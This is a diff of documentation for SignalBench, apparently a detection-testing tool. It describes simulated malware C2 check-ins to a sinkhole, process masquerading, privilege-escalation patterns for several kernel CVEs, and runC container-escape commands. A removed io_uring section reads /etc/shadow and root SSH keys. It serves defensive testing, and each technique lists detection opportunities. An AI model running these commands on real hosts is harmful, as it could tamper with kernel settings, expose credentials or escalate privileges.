+| Volt Typhoon user agent, address in Host | the same | the address it is sent to: the sinkhole's, or the victim's under Voltron | 2048899 |
+
+The sinkhole answers the second with the page it has for its bare address, nginx's welcome page. Neither is sent with a published name, and no check request goes out: the report on this User-Agent names no server.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_volttyphoon.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Palo Alto Networks: threat 86758, `Generic Malicious User-Agent Detection` (Critical), as seen on 2026-12-24 with the reference script and the server's address in the Host header, as the second request has it, and on 2026-12-25 when SignalBench sent it with a name there, as the first has it
+- Emerging Threats rule 2048899
+- Tab characters in a User-Agent
+
+### T1071-IOC-KAPEKA - Suspicious Domain Connections - Kapeka Check-in
+
+Description:  
+A request for the orders of Kapeka ([S1190](https://attack.mitre.org/software/S1190/)), a Windows backdoor used in Eastern Europe since 2022 and tied to the Sandworm group.
+
+The request, with the Host header `kapeka.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| Kapeka check-in | GET `/kapeka`, no User-Agent | none; the answer: 2052172 to 2052179 | `88.80.148[.]65` |
+
+The server is from WithSecure, 2024.
+
+The request has nothing of Kapeka's in it. The sinkhole answers with a JSON page of its eight orders (run a command, read or write a file, launch a process, remove itself ...), which is what the rules look for. SignalBench follows none of them; the result says whether the page came back.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_kapeka.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Emerging Threats rules 2052172 to 2052179, one for each order in the answer
+- Palo Alto Networks: for the published address the URL category `malware` and threat 14984, `Suspicious HTTP Evasion Found` (Informational), as seen on 2026-12-24 with the reference script ([the published names](#the-published-names))
+
+### T1071-IOC-HADES - Suspicious Domain Connections - Hades Check-in
+
+Description:  
+The request of a downloader of Hades, the group behind Olympic Destroyer ([S0365](https://attack.mitre.org/software/S0365/)), the malware of the Winter Olympics of 2018. This is an attack on ordinary IT, not on industrial systems.
+
+The request, with the Host header `hades.t1071.signalbench.sigre.xyz`:
+
+| Check-in | Request | Emerging Threats rule | Sent again as |
+|----------|---------|-----------------------|---------------|
+| Hades downloader | GET `/check/index`, `Connection: Keep-Alive`, no User-Agent | 2026619 | `findupdatems[.]com` |
+
+The server is from Check Point, 2018.
+
+Parameters:
+- `log_file`: Path to save connection log (default: /tmp/signalbench_t1071_hades.log)
+- `timeout`: Seconds to wait for each connection, and for each answer; at most 6 with a Voltron victim (default: 3)
+
+Artefacts:
+- Connection log at the configured log_file path (removed at cleanup)
+
+Detection opportunities:
+- Emerging Threats rule 2026619
+- An HTTP request with no User-Agent
 
 ## DEFENSE EVASION - Process Manipulation
 
@@ -2956,7 +3526,7 @@ How it works:
 1. Records original process name from /proc/self/comm
 2. Uses prctl(PR_SET_NAME) to change the main process name
 3. Writes directly to /proc/self/comm as an alternative method
-4. Spawns a bash helper script that renames itself, then forks four subshell children renamed to `kworker`, `apache2`, `sshd`, and `crond`. Each child writes a stage file at `/tmp/.cache-masq-<name>` and attempts a TCP connect to the sinkhole via bash `/dev/tcp/<sinkhole>/80`. A real `[kworker]` thread does not open user-space sockets or write to user paths - this is the strong behavioural signal.
+4. Spawns a bash helper script that renames itself, then forks four subshell children renamed to `kworker`, `apache2`, `sshd`, and `crond`. Each child writes a stage file, `signalbench_masq_<name>` in the run's private directory, and attempts a TCP connect to the sinkhole via bash `/dev/tcp/<sinkhole>/80`. A real `[kworker]` thread does not open user-space sockets or write to user paths - this is the strong behavioural signal.
 5. Restores the original process name after demonstration
 6. Generates telemetry for process monitoring detection
 
@@ -2966,8 +3536,7 @@ Parameters:
 
 Artefacts:
 - Masquerading log file (cleaned up automatically)
-- Stage files at `/tmp/.cache-masq-{kworker,apache2,sshd,crond}` (cleaned up automatically)
-- Helper script at `/tmp/signalbench_masq_child.sh` (cleaned up automatically)
+- The run's private directory with the helper script `signalbench_masq_child.sh` and the stage files `signalbench_masq_{kworker,apache2,sshd,crond}` (cleaned up automatically)
 
 Detection opportunities:
 - prctl syscalls with PR_SET_NAME
@@ -3018,32 +3587,32 @@ Executes the CVE-2024-1086 nftables exploit pattern, targeting a double-free vul
 
 How it works:
 1. Creates user namespace via unshare --user (if available)
-2. Initialises nftables table (signalbench_exploit_table)
+2. Creates the nftables table `table_name`. One that is already there and does not start with `signalbench` is refused
 3. Creates chain with base hook configuration
-4. Adds rules with verdict patterns (accept, drop, reject, queue)
+4. Adds rules with verdict patterns (accept, drop, reject, queue), all matching only the source address 192.0.2.1 (TEST-NET-1), so no traffic of the host is ever affected
 5. Performs rapid rule creation/deletion cycles to trigger memory patterns
 6. Executes fork operations mimicking exploit behaviour
-7. Writes a recognisable PoC artefact at `/tmp/cve-2024-1086-poc-<pid>.c` containing a fragment with the CVE ID, characteristic kernel API references (`nft_setelem_catchall`, `nf_tables`), and a published-reference comment. Holds the file for 2 seconds so file-content scanners can register it, then removes it (or retains it under `--no-cleanup`).
+7. Writes a recognisable PoC artefact at `/tmp/signalbench_cve-2024-1086-poc-<pid>.c` containing a fragment with the CVE ID, characteristic kernel API references (`nft_setelem_catchall`, `nf_tables`), and a published-reference comment. Holds the file for 2 seconds so file-content scanners can register it, then removes it (or retains it under `--no-cleanup`).
 8. Complete cleanup removes all nftables rules and tables
 
 Commands executed:
 ```bash
-unshare --user --map-root-user /bin/true
-nft add table ip signalbench_exploit_table
-nft add chain ip signalbench_exploit_table exploit_chain { type filter hook input priority 0 \; }
-nft add rule ip signalbench_exploit_table exploit_chain accept
-nft delete table ip signalbench_exploit_table
+unshare --user --map-root-user echo "Namespace created successfully"
+nft add table ip signalbench_test
+nft add chain ip signalbench_test test_chain { type filter hook input priority 0 \; }
+nft add rule ip signalbench_test test_chain ip saddr 192.0.2.1 counter accept
+nft delete table ip signalbench_test
 ```
 
 Parameters:
-- `output_dir`: Directory for logs and artefacts
-- `rule_iterations`: Number of rule manipulation cycles (default: 50)
-- `fork_attempts`: Number of fork operations (default: 10)
+- `table_name`: Name for the nftables test table (default: `signalbench_test`)
+- `chain_name`: Name for the nftables test chain (default: `test_chain`)
+- `namespace_attempts`: Number of user namespace creation attempts (default: `3`)
 
 Verification phase:
 - Uses shared `verify_command` helper to run `/bin/sh -c "id -u"` after the exploit chain completes. The shell wrap places the verification under a sh -> id process tree rather than signalbench -> id, matching the post-exploitation lineage real tooling produces.
 - Logs `[CVE-2024-1086] [VERIFIED] id ok: 0` when privilege escalation is achieved
-- On success, additionally logs `[CVE-2024-1086] [CRITICAL] Privilege escalation VERIFIED: id ok: 0`
+- If SignalBench was not root to begin with, a success also logs `[CVE-2024-1086] [CRITICAL] Privilege escalation VERIFIED: id ok: 0`; as root the line reads `[VERIFIED] id ok: 0 (was already root -- no escalation)` instead
 - Logs `[CVE-2024-1086] [UNVERIFIED] <reason>` on a patched kernel (expected outcome)
 - Verification is always attempted; force mode does not skip it
 
@@ -3054,7 +3623,7 @@ Detection opportunities:
 - Process forking patterns during rule manipulation
 - nft command execution with specific table names
 - A `/bin/sh -c "id -u"` invocation immediately after the exploit chain (post-exploit EUID check under a shell parent)
-- File write to `/tmp/cve-2024-1086-poc-*.c` containing CVE-keyed PoC content (file reputation and AV file scanners)
+- File write to `/tmp/signalbench_cve-2024-1086-poc-*.c` containing CVE-keyed PoC content (file reputation and AV file scanners)
 
 ### T1068.002 - CVE-2025-38352 POSIX CPU Timer Race
 
@@ -3068,8 +3637,8 @@ How it works:
 4. Attempts timer deletion race via rapid timer_delete calls
 5. Uses ptrace operations for process tracing (optional)
 6. Simulates signalfd for timer signal handling
-7. Writes a recognisable PoC artefact at `/tmp/cve-2025-38352-poc-<pid>.c` containing a fragment with the CVE ID, the affected kernel path (`kernel/time/posix-cpu-timers.c`), and characteristic API references (`timer_create`, `SIGEV_THREAD_ID`, `tgkill`). Holds the file for 2 seconds, then removes it (or retains under `--no-cleanup`).
-8. Complete cleanup kills child processes and removes temp files
+7. Writes a recognisable PoC artefact at `/tmp/signalbench_cve-2025-38352-poc-<pid>.c` containing a fragment with the CVE ID, the affected kernel path (`kernel/time/posix-cpu-timers.c`), and characteristic API references (`timer_create`, `SIGEV_THREAD_ID`, `tgkill`). Holds the file for 2 seconds, then removes it (or retains under `--no-cleanup`).
+8. Cleanup removes the run's files. It signals no recorded PID (one could be another process's by then): the program's children end with it
 
 Commands executed:
 ```bash
@@ -3079,15 +3648,14 @@ strace -e timer_create,timer_delete,fork ./timer_race
 ```
 
 Parameters:
-- `output_dir`: Directory for logs and compiled binaries
-- `child_count`: Number of child processes to spawn (default: 5)
-- `race_iterations`: Number of race attempts (default: 100)
+- `race_attempts`: Number of race condition attempts (default: `5`)
+- `child_processes`: Number of child processes to fork (default: `4`)
 - `use_ptrace`: Enable ptrace operations (default: true)
 
 Verification phase:
 - Uses shared `verify_command` helper to run `/bin/sh -c "id -u"` after the exploit chain completes. The shell wrap places the verification under a sh -> id process tree rather than signalbench -> id.
 - Logs `[CVE-2025-38352] [VERIFIED] id ok: 0` when privilege escalation is achieved
-- On success, additionally logs `[CVE-2025-38352] [CRITICAL] Privilege escalation VERIFIED: id ok: 0`
+- If SignalBench was not root to begin with, a success also logs `[CVE-2025-38352] [CRITICAL] Privilege escalation VERIFIED: id ok: 0`; as root the line reads `[VERIFIED] id ok: 0 (was already root -- no escalation)` instead
 - Logs `[CVE-2025-38352] [UNVERIFIED] <reason>` on a patched kernel (expected outcome)
 - Verification is always attempted; force mode does not skip it
 
@@ -3098,7 +3666,7 @@ Detection opportunities:
 - signalfd creation for timer signals
 - C compilation followed by immediate execution
 - A `/bin/sh -c "id -u"` invocation immediately after the exploit chain (post-exploit EUID check under a shell parent)
-- File write to `/tmp/cve-2025-38352-poc-*.c` containing CVE-keyed PoC content
+- File write to `/tmp/signalbench_cve-2025-38352-poc-*.c` containing CVE-keyed PoC content
 
 ### T1068.003 - CVE-2025-40190 Ext4 Xattr Underflow
 
@@ -3106,31 +3674,31 @@ Description:
 Executes the CVE-2025-40190 ext4 extended attribute underflow exploit pattern. Manipulates extended attributes on test files to trigger refcount underflow conditions in the ext4 filesystem.
 
 How it works:
-1. Creates test files in /tmp/signalbench_xattr_test/
+1. Creates test files in the run's private directory, `/tmp/signalbench_xattr_<session>_<random>/` (0700)
 2. Sets extended attributes using setfattr with specific patterns
 3. Performs rapid xattr set/get cycles to manipulate refcounts
 4. Uses getfattr to read back and verify attribute states
 5. Attempts attribute deletion and recreation sequences
-6. Writes a recognisable PoC artefact at `/tmp/cve-2025-40190-poc-<pid>.c` containing a fragment with the CVE ID, the affected kernel path (`fs/ext4/xattr.c`), and the characteristic `EXT4_XATTR_PAD` underflow trigger constants. Holds the file for 2 seconds, then removes it (or retains under `--no-cleanup`).
+6. Writes a recognisable PoC artefact at `/tmp/signalbench_cve-2025-40190-poc-<pid>.c` containing a fragment with the CVE ID, the affected kernel path (`fs/ext4/xattr.c`), and the characteristic `EXT4_XATTR_PAD` underflow trigger constants. Holds the file for 2 seconds, then removes it (or retains under `--no-cleanup`).
 7. Complete cleanup removes all test files and attributes
 
 Commands executed:
 ```bash
-setfattr -n user.signalbench.test -v "exploit_pattern_data" /tmp/test_file
-setfattr -n trusted.overlay.opaque -v "y" /tmp/test_file
-getfattr -n user.signalbench.test /tmp/test_file
-setfattr -x user.signalbench.test /tmp/test_file
+setfattr -n user.signalbench.test -v "exploit_pattern_data" /tmp/signalbench_xattr_.../xattr_test_0.dat
+setfattr -n trusted.overlay.opaque -v "y" /tmp/signalbench_xattr_.../xattr_test_0.dat
+getfattr -n user.signalbench.test /tmp/signalbench_xattr_.../xattr_test_0.dat
+setfattr -x user.signalbench.test /tmp/signalbench_xattr_.../xattr_test_0.dat
 ```
 
 Parameters:
-- `output_dir`: Directory for test files
-- `test_file_count`: Number of test files to create (default: 5)
-- `xattr_iterations`: Number of xattr manipulation cycles (default: 50)
+- `num_files`: Number of test files to create (default: `5`)
+- `xattr_iterations`: Number of xattr manipulation cycles (default: 10)
+- `xattr_size`: Size of xattr value in bytes (default: `256`)
 
 Verification phase:
 - Uses shared `verify_command` helper to run `/bin/sh -c "id -u"` after the exploit chain completes. The shell wrap places the verification under a sh -> id process tree rather than signalbench -> id.
 - Logs `[CVE-2025-40190] [VERIFIED] id ok: 0` when privilege escalation is achieved
-- On success, additionally logs `[CVE-2025-40190] [CRITICAL] Privilege escalation VERIFIED: id ok: 0`
+- If SignalBench was not root to begin with, a success also logs `[CVE-2025-40190] [CRITICAL] Privilege escalation VERIFIED: id ok: 0`; as root the line reads `[VERIFIED] id ok: 0 (was already root -- no escalation)` instead
 - Logs `[CVE-2025-40190] [UNVERIFIED] <reason>` on a patched kernel (expected outcome)
 - Verification is always attempted; force mode does not skip it
 
@@ -3141,13 +3709,14 @@ Detection opportunities:
 - Trusted namespace xattr manipulation
 - File operations in temporary directories
 - A `/bin/sh -c "id -u"` invocation immediately after the exploit chain (post-exploit EUID check under a shell parent)
-- File write to `/tmp/cve-2025-40190-poc-*.c` containing CVE-keyed PoC content
+- File write to `/tmp/signalbench_cve-2025-40190-poc-*.c` containing CVE-keyed PoC content
 
 ### T1068.004 - CVE-2026-31431 Copy Fail
 
 Description:
-Executes the CVE-2026-31431 AF_ALG + splice + recv syscall chain against /usr/bin/su (Phase 1),
-then writes the original copy.fail/exp proof-of-concept script to /tmp as a non-executed file
+Executes the CVE-2026-31431 AF_ALG + splice + recv syscall chain against a private setuid copy of
+/usr/bin/su (Phase 1; root-owned, in a 0700 directory, removed at cleanup -- never the real one,
+whose cached pages a vulnerable kernel would change for everyone), then writes the original copy.fail/exp proof-of-concept script to /tmp as a non-executed file
 artefact and deletes it (Phase 2). The two phases are complementary detection surfaces and both
 run from a single `signalbench run T1068.004` invocation.
 
@@ -3163,7 +3732,8 @@ How it works:
 Phase 1 - AF_ALG syscall chain (37-chunk loop):
 
 1. Target file preparation:
-   - open(/usr/bin/su, O_RDONLY) and fstat to confirm SUID flag
+   - copy /usr/bin/su into a private 0700 directory, setuid root (as root; `target_file` names a file instead)
+   - open(the copy, O_RDONLY) and fstat to confirm SUID flag
    - read(first 4096 bytes) to warm the page cache
 
 2. Per-chunk loop (37 iterations x 4 bytes = 148-byte counter-pattern payload):
@@ -3221,7 +3791,7 @@ bind(alg_fd, {salg_type="aead", salg_name="authencesn(hmac(sha256),cbc(aes))"})
 setsockopt(alg_fd, SOL_ALG, ALG_SET_KEY, copy_fail_key, 40)
 setsockopt(alg_fd, SOL_ALG, ALG_SET_AEAD_AUTHSIZE, NULL, 4)
 accept(alg_fd, NULL, NULL) -> tfm_fd
-open("/usr/bin/su", O_RDONLY) -> file_fd
+open("<private setuid copy of su>", O_RDONLY) -> file_fd
 fstat(file_fd, ...)
 read(file_fd, buf, 4096)
 sendmsg(tfm_fd, {iov=[0x41*4 || chunk], cmsg=[ALG_SET_OP, ALG_SET_IV, ALG_SET_AEAD_AUTHSIZE]}, MSG_MORE)
@@ -3235,7 +3805,7 @@ unlinkat(AT_FDCWD, "/tmp/signalbench_copyfail_<pid>.py")                    [Pha
 ```
 
 Parameters:
-- `target_file`: Target setuid binary for page-cache write (default: /usr/bin/su)
+- `target_file`: Target setuid binary for the page-cache write (no default: a private copy of /usr/bin/su is made). Naming a file, such as /usr/bin/su, targets that file itself: an explicit opt-in, since on a vulnerable kernel its cached pages are written
 
 Detection opportunities:
 - Phase 1 syscall signals:
@@ -3263,111 +3833,9 @@ Detection opportunities:
 
 ---
 
-### T1106-IOURING - io_uring Syscall-less Recon & C2 (RingReaper)
+## PRIVILEGE ESCALATION - Container Escape: RunC CVE Exploits
 
-Description:
-Recreates the io_uring EDR-evasion technique popularised by the RingReaper post-exploitation
-agent (Aug 2025). Drives real post-exploitation I/O ENTIRELY through io_uring
-submission/completion rings: reading sensitive files (/etc/passwd T1005; /etc/shadow plus
-the first /root/.ssh/id_* private key when root, T1003.008/T1552.004), enumerating active
-TCP connections (/proc/net/tcp, T1049) and logged-in users (utmp, T1033), statx-probing common
-SUID binaries for privesc recon, a chained Connect->Send->Recv C2 exchange plus a separate
-IORING_OP_WRITE second-channel beacon to the SignalBench sinkhole, and reading the stdout of
-benign recon commands (whoami / id / hostname / uname -a) back through the ring
-(IORING_OP_READ on the pipe fd). Prefers SQPOLL ring mode so the kernel polls the SQ on a
-dedicated thread (`iou-sqp-<pid>`) and userspace makes ZERO io_uring_enter syscalls for
-in-flight ops -- falls back to standard mode if SQPOLL setup is refused (CAP_SYS_NICE missing
-on kernels < 5.13). Because the work is driven by the ring rather than the
-openat/read/connect/recvfrom/statx/write syscalls, a sensor that only hooks syscalls sees
-none of it. This doubles as a coverage test: if the operator's XDR/EDR raises nothing, that is
-the io_uring blind spot being measured. Every host operation is read-only and the only egress
-targets the sinkhole; cleanup removes the session log directory. Requires a kernel >= 5.6
-with io_uring enabled (>= 5.13 for unprivileged SQPOLL).
-
-How it works:
-1. Builds an io_uring instance preferring SQPOLL (`IoUring::builder().setup_sqpoll(2000)`); on
-   EPERM (CAP_SYS_NICE missing) or any other setup error, transparently falls back to a
-   standard ring (`IoUring::new(32)`). The selected mode (`sqpoll` | `standard`) is recorded
-   in the session report.
-2. Submits OpenAt + Read + Close SQEs for the configured target file (default: /etc/passwd)
-   via the ring -- no openat / read / close syscalls.
-3. Submits OpenAt + Read SQEs for /proc/net/tcp to enumerate active TCP connections, with a
-   short post-pass that counts newline-delimited entries.
-4. Submits OpenAt + Read SQEs for /run/utmp (or /var/run/utmp as fallback) to read logged-in
-   users.
-5. When running as root: extends the read pass with /etc/shadow (T1003.008) and the first
-   id_* private key under /root/.ssh (T1552.004) -- via the same OpenAt+Read+Close helper, so
-   the mechanism is identical. Non-root invocations cleanly skip these with a reason.
-6. Submits Statx SQEs over a fixed set of common SUID binaries (/usr/bin/sudo, passwd, mount,
-   umount, su, chsh, chfn, newgrp, pkexec, /bin/ping) and flags any candidate whose st_mode
-   has the S_ISUID bit set; results logged for privesc-recon context.
-7. Spawns a small set of benign read-only recon commands (whoami, id, hostname, uname -a)
-   with stdout piped, then submits an IORING_OP_READ SQE for each child's pipe fd to read its
-   output back through the ring. The spawn itself uses fork+execve (the kernel has no
-   IORING_OP_EXEC), but every byte of command output crosses the io_uring channel rather than
-   a read(2) syscall -- mirroring the published RingReaper behaviour. Children are reaped
-   before each iteration returns.
-8. C2 exchange: a single linked chain (IOSQE_IO_LINK) of Connect -> Send -> Recv to the
-   SignalBench sinkhole on port 80, submitted in one submit_and_wait(3). Under SQPOLL this
-   produces zero io_uring_enter syscalls; under standard mode exactly one.
-9. Second-channel beacon via IORING_OP_WRITE on the same sinkhole socket fd, tagged with a
-   distinct URL path (/t1106-iouring-write). Exercises a different opcode so EDR rules that
-   only key on Send/Recv have a separate IoC to fail.
-10. Closes the socket via OP_CLOSE (with libc::close fallback) and writes a session log under
-    /tmp/signalbench_t1106_<session>/ summarising every step's outcome and the selected ring
-    mode. Cleanup removes the directory.
-
-Commands executed:
-```
-io_uring_setup(ring_size, params, IORING_SETUP_SQPOLL?)   [only syscall for ring creation]
--- all subsequent I/O via the ring (standard: one io_uring_enter per submit_and_wait,
-   SQPOLL: zero io_uring_enter for in-flight ops) --
-openat   /etc/passwd                [OpenAt SQE]
-read     /etc/passwd                [Read SQE]
-close    /etc/passwd                [Close SQE]
-openat   /proc/net/tcp              [OpenAt + Read + Close SQEs]
-openat   /run/utmp                  [OpenAt + Read + Close SQEs]
-openat   /etc/shadow                [root only: OpenAt + Read + Close SQEs]
-openat   /root/.ssh/id_*            [root only: first private key found]
-statx    {sudo,passwd,mount,...}    [Statx SQEs, no statx syscalls]
-read     <whoami stdout pipe>       [Read SQE on child pipe fd]
-read     <id stdout pipe>           [Read SQE on child pipe fd]
-read     <hostname stdout pipe>     [Read SQE on child pipe fd]
-read     <uname -a stdout pipe>     [Read SQE on child pipe fd]
-connect+send+recv  <sinkhole>:80    [ONE linked chain (IOSQE_IO_LINK), one submit]
-write              <sinkhole>:80    [OP_WRITE second-channel beacon, distinct URL]
-close              <sinkhole>:80    [Close SQE on sinkhole fd]
-```
-
-Parameters:
-- `target_file`: Sensitive file read via io_uring OpenAt+Read. Read-only. Default: /etc/passwd
-
-Detection opportunities:
-- io_uring_setup() at process start with IORING_SETUP_SQPOLL is a strong IoC by itself; the
-  SQPOLL ring spawns a kernel thread visible as `iou-sqp-<pid>` in `ps -ef` / `top`.
-- io_uring_enter() syscalls: zero under SQPOLL, a small bounded count (typically <= 5) under
-  standard mode for the same technique -- much lower than a naive port would produce.
-- Processes holding anonymous [io_uring] inode fds in /proc/[pid]/fd.
-- A conspicuous ABSENCE of openat/read/connect/recvfrom/statx/write syscalls for activity
-  that demonstrably touched files and the network -- the tell-tale gap for syscall-audit
-  sensors.
-- Coverage of the IORING_OP_WRITE opcode in addition to Send/Recv -- an early-gen
-  io_uring-rule gap exercised by the second-channel beacon.
-- eBPF/KRSI-LSM, Falco, and Tetragon io_uring rules that instrument the ring submission path
-  (e.g. `io_uring_submit_sqe`) rather than individual syscalls.
-- IMPORTANT: classic syscall hooking and seccomp-based auditing will NOT see this technique;
-  if the sensor raises nothing, that is the io_uring coverage gap being measured.
-- Hardened hosts can neutralise io_uring entirely via sysctl kernel.io_uring_disabled=2.
-
-**References:**
-- AhnLab Security Emergency Response Center (ASEC), August 2025 -- original RingReaper
-  post-exploitation agent reporting and io_uring opcode analysis
-
----
-
-## CONTAINER ESCAPE - RunC CVE Exploits
-
-### T1611.012 - RunC Masked Path Escape (CVE-2025-31133)
+### T1611.012 - RunC Masked Path Escape
 
 Description:
 Executes the CVE-2025-31133 runC masked path escape pattern. Attempts to bypass container isolation by creating symlinks to masked paths and attempting bind mount operations.
@@ -3378,21 +3846,22 @@ How it works:
    - /proc/sys/kernel/core_pattern
    - /proc/sysrq-trigger
    - /proc/sys/kernel/modprobe
-3. Attempts bind mount operations to expose masked paths
+3. Attempts bind mount operations to expose masked paths, in a mount namespace of their own
 4. Probes masked path accessibility via read/stat operations
-5. Attempts writes to exposed paths (if accessible)
-6. Complete cleanup removes symlinks and unmounts
+5. Attempts writes to exposed paths: core_pattern and modprobe are opened for writing and the value goes to /dev/null, so the kernel's settings never change -- not on a host with `--force`, and not on the host of a privileged container
+6. Verifies that the settings are what they were; cleanup removes the symlinks
 
 Commands executed:
 ```bash
-ln -sf /proc/sys/kernel/core_pattern /tmp/masked_link
-mount --bind /host/path /container/path
+# symlinks: /tmp/signalbench_symlinks_<random>/masked_target_<n> -> the paths of step 2
+unshare --mount mount --bind /dev/null /tmp/signalbench_masked_path_<random>/mount_test/null_bind
 cat /proc/sys/kernel/core_pattern
+sh -c "echo '|/tmp/test_handler %p' > /proc/sys/kernel/core_pattern > /dev/null"   # opened, not written
 ```
 
 Parameters:
 - `output_dir`: Directory for logs and artefacts
-- `target_paths`: Comma-separated list of paths to target
+- `symlink_base`: Base directory for creating symlinks (default: `/tmp/signalbench_symlinks`)
 
 Detection opportunities:
 - Symlink creation targeting /proc paths
@@ -3401,7 +3870,7 @@ Detection opportunities:
 - /proc/sys/kernel/* access patterns
 - Container escape telemetry signatures
 
-### T1611.013 - RunC Console Escape (CVE-2025-52565)
+### T1611.013 - RunC Console Escape
 
 Description:
 Executes the CVE-2025-52565 runC console escape pattern. Manipulates /dev/pts entries and attempts to bind mount console devices to escape container isolation.
@@ -3421,14 +3890,14 @@ How it works:
 Commands executed:
 ```bash
 ls -la /dev/pts/
-ln -sf /dev/console /tmp/console_link
-mount --bind /dev/pts/0 /dev/console
-mknod /tmp/test_console c 5 1
+# symlinks: /tmp/signalbench_console_symlinks_<random>/console_target_<n>, pts_link_<n>
+mknod /tmp/signalbench_console_escape_<random>/console_bind c 5 1
+unshare --mount mount --bind /dev/console /tmp/signalbench_console_escape_<random>/console_bind
 ```
 
 Parameters:
 - `output_dir`: Directory for logs and artefacts
-- `console_targets`: Comma-separated list of console targets
+- `symlink_base`: Base directory for creating symlinks (default: `/tmp/signalbench_console_symlinks`)
 
 Detection opportunities:
 - /dev/pts enumeration
@@ -3437,35 +3906,35 @@ Detection opportunities:
 - mknod syscalls for character devices
 - PTY manipulation patterns
 
-### T1611.014 - RunC Procfs Escape (CVE-2025-52881)
+### T1611.014 - RunC Procfs Escape
 
 Description:
 Executes the CVE-2025-52881 runC procfs escape pattern. Manipulates mount propagation and attempts to access writable /proc entries to escape container restrictions.
 
 How it works:
-1. Attempts shared mount manipulation (mount --make-shared /proc)
+1. Attempts shared mount manipulation (mount --make-shared /proc, --make-rslave /), in a mount namespace of its own
 2. Creates symlinks targeting /proc/sys/kernel/* paths
 3. Probes procfs write accessibility for kernel parameters:
    - /proc/sys/kernel/hostname
    - /proc/sys/kernel/core_pattern
    - /proc/sys/kernel/panic
-   - /proc/sys/kernel/randomize_va_space
-4. Attempts writes to writable /proc entries
+   - and modprobe, domainname, shmmax, shmall, panic_on_oops, fs/file-max, net/core/somaxconn
+4. Attempts writes to writable /proc entries: the hostname in a UTS namespace of its own, core_pattern and panic opened for writing with the value sent to /dev/null
 5. Enumerates sysctl entries via /proc/sys traversal
-6. Complete cleanup restores original values and reverts mount changes
+6. Verifies that the settings are what they were; there is nothing to restore
 
 Commands executed:
 ```bash
-mount --make-shared /proc
+unshare --mount mount --make-shared /proc
 ls -la /proc/sys/kernel/
 cat /proc/sys/kernel/hostname
-echo "test" > /proc/sys/kernel/hostname
+unshare --uts sh -c "echo 'signalbench-test' > /proc/sys/kernel/hostname"
 sysctl -a
 ```
 
 Parameters:
 - `output_dir`: Directory for logs and artefacts
-- `proc_targets`: Comma-separated list of /proc paths to target
+- `symlink_base`: Base directory for creating symlinks (default: `/tmp/signalbench_procfs_symlinks`)
 
 Detection opportunities:
 - Mount propagation changes (make-shared, make-slave)
@@ -3478,29 +3947,30 @@ Detection opportunities:
 
 ## COMMAND AND CONTROL - Protocol Tunneling
 
-### T1572-SOFTETHER -- SoftEther / PacketiX VPN Protocol Tunneling
+### T1572-SOFTETHER - Protocol Tunneling - SoftEther / PacketiX VPN Simulation
 
 **MITRE ATT&CK:** [T1572 -- Protocol Tunneling](https://attack.mitre.org/techniques/T1572/)  
 **Threat actor reference:** Unit42 CL-STA-1062 / TinyRCT backdoor (2024) -- adversaries deployed SoftEther VPN as a covert C2 tunnel, routing traffic through the VPN protocol to bypass perimeter controls.
 
 Description:
 
-Simulates three SoftEther VPN (commercially marketed as PacketiX VPN) sessions against the sinkhole on port 992. Each session executes a three-round HTTPS POST handshake using the binary PACK wire format from SoftEther's `src/Mayaqua/Pack.c`: `hello` (version negotiation + random challenge), `login` (hub/username/auth-method), and `getconfig` (tunnel configuration request). All three rounds share a single persistent TLS connection per session, mirroring real SoftEther client behaviour (`src/Cedar/Connection.c`).
+Simulates three SoftEther VPN (commercially marketed as PacketiX VPN) sessions against the sinkhole on port 992. Each session executes a three-round HTTPS POST handshake using the binary PACK wire format from SoftEther's `src/Mayaqua/Pack.c`: `hello` (version negotiation + random challenge), `login` (hub/username/auth-method), and `getconfig` (tunnel configuration request). All nine POSTs go through one `reqwest` client built once per run, with `Connection: Keep-Alive`, and a 200 ms pause between sessions.
 
 Total traffic: **3 sessions x 3 rounds = 9 HTTPS POST requests** to `https://signalbench-vpn.cn:992/vpnsvc/connect.cgi`, approximately matching the SharePoint exfiltration baseline (~10 requests).
 
-PA-440 App-ID classifies the bidirectional TLS + HTTP-PACK flow as `softether-vpn` / `PacketiX VPN` (both labels appear in Palo Alto's App-ID database for this protocol).
+Palo Alto App-ID classifies the bidirectional TLS + HTTP-PACK flow as `softether-vpn` / `PacketiX VPN` (both labels appear in Palo Alto's App-ID database for this protocol).
 
 How it works:
 
 1. Resolves sinkhole IP from `sinkhole.signalbench.sigre.xyz`
-2. Builds a `reqwest` HTTPS client with `danger_accept_invalid_certs` and resolves `signalbench-vpn.cn` to the sinkhole -- SNI carries the VPN hostname while traffic routes to the sinkhole
-3. For each of 3 sessions, sends 3 binary PACK POST requests on a persistent TLS connection:
+2. Builds a `reqwest` HTTPS client with `danger_accept_invalid_certs` and resolves `signalbench-vpn.cn` to the sinkhole -- SNI carries the VPN hostname while traffic routes to the sinkhole, never through a proxy set in the environment
+3. For each of 3 sessions, sends 3 binary PACK POST requests:
    - **hello**: client version (`0x00020064`), build (`9737`), client string, random u32 ID, 20-byte random challenge
    - **login**: hub name (`VPN`), username (`vpn`), auth method (`anonymous`)
    - **getconfig**: tunnel configuration request
 4. PACK bodies use 4-byte BE element count + typed elements (INT/STR/DATA) as defined in `src/Mayaqua/Pack.c`
-5. User-Agent matches exact SoftEther string from `src/Cedar/Http.c`: `Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1; .NET CLR 1.1.4322; .NET CLR 2.0.50727)`
+5. Reports `PARTIAL` when fewer than nine POSTs were answered and `FAILED` when none was
+6. User-Agent matches exact SoftEther string from `src/Cedar/Http.c`: `Mozilla/4.0 (compatible; MSIE 6.0; Windows NT 5.1; SV1; .NET CLR 1.1.4322; .NET CLR 2.0.50727)`
 
 Sinkhole requirements:
 
@@ -3513,9 +3983,545 @@ Parameters:
 - `log_file` (default: `/tmp/signalbench_t1572_softether.log`) -- path for connection log
 - `timeout` (default: `5`) -- per-request timeout in seconds
 
+Artefacts:
+
+- Connection log at the configured `log_file` path (removed at cleanup)
+
 Detection opportunities:
 
